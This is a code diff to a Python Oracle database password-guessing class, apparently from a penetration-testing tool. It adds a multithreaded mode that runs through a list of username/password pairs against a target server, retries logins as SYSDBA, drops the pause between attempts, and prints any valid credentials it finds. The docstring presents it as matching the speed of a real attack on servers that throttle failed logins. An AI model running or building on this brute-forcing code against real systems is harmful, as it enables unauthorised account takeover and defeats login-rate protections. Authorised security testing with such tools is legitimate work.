@@ -167,6 +167,8 @@ class PasswordGuesser (OracleDatabase):
 		By default, the constructor defines an attack thanks to ONE file wich contains usernames & passwords (with a separator).
 		Return True if no error, owtherwise False (i.e. pb with accounts)
 		'''
+		if self.args.get('threads', 1) and self.args['threads'] > 1:
+			return self.__searchValideAccountsParallel__()
 		userChoice = 1
 		lockedUsernames = []
 		logging.info("Searching valid accounts on {0}:{1}/{2}".format(self.args['server'], self.args['port'], getSIDorServiceNameWithType(self.args)))
@@ -219,6 +221,69 @@ class PasswordGuesser (OracleDatabase):
 				sleep(self.timeSleep)
 		pbar.finish()
 		logging.debug("All these accounts are locked according to errors: {0}".format(lockedUsernames))
+		return True
+
+	def __buildDsn__(self):
+		'''
+		Build the python-oracledb dsn (connect descriptor) for the current target.
+		Same descriptor the serial path builds in __generateConnectionString__, but
+		without touching self.args, so it is safe to reuse from several threads.
+		'''
+		if self.args.get('serviceName') is not None:
+			connectData = "SERVICE_NAME={0}".format(self.args['serviceName'])
+		else:
+			connectData = "SID={0}".format(self.args['sid'])
+		return "(DESCRIPTION=(ADDRESS_LIST=(ADDRESS=(PROTOCOL=TCP)(Host={0})(Port={1})))(CONNECT_DATA=({2})))".format(self.args['server'], self.args['port'], connectData)
+
+	def __tryOneAccount__(self, dsn, login, password):
+		'''
+		Try a single login/password against dsn in its own connection, used by the
+		parallel path. Returns (login, password) on success, else None. Never raises:
+		a bad credential is just a failed attempt. Does not touch self.args, so it is
+		safe to call from worker threads.
+		'''
+		import oracledb
+		for mode in ({}, {'mode': oracledb.SYSDBA}):
+			try:
+				con = oracledb.connect(user=login, password=password, dsn=dsn, **mode)
+				con.close()
+				return (login, password)
+			except Exception as e:
+				msg = str(e)
+				# only a SYS account needs the SYSDBA retry; anything else is a real miss
+				if self.ERROR_NOT_SYSDBA in msg:
+					continue
+				if self.ERROR_ACCOUNT_LOCKED in msg:
+					logging.info("{0} account is locked".format(repr(login)))
+				return None
+		return None
+
+	def __searchValideAccountsParallel__(self):
+		'''
+		Opt-in parallel variant of searchValideAccounts (--threads N, N>1). Each
+		worker uses its own connection, so this emulates the speed of a real attack
+		against a server that throttles failed logins. It always tests every account
+		(no interactive "already tested" prompt and no --sleep pause between tries).
+		Returns True.
+		'''
+		from concurrent.futures import ThreadPoolExecutor, as_completed
+		nbThreads = self.args['threads']
+		logging.info("Searching valid accounts on {0}:{1}/{2} with {3} parallel threads".format(self.args['server'], self.args['port'], getSIDorServiceNameWithType(self.args), nbThreads))
+		if len(self.accounts) == 0:
+			return False
+		dsn = self.__buildDsn__()
+		pbar, nb = self.getStandardBarStarted(len(self.accounts)), 0
+		with ThreadPoolExecutor(max_workers=nbThreads) as pool:
+			futures = [pool.submit(self.__tryOneAccount__, dsn, acc[0], acc[1]) for acc in self.accounts]
+			for future in as_completed(futures):
+				nb += 1
+				pbar.update(nb)
+				result = future.result()
+				if result is not None:
+					login, password = result
+					self.valideAccounts[login] = password
+					self.args['print'].goodNews(stringToLinePadded("Valid credentials found: {0}/{1}. Continue... ".format(login, password)))
+		pbar.finish()
 		return True
 
 	def __saveThisLoginInFileIfNotExist__(self,login):
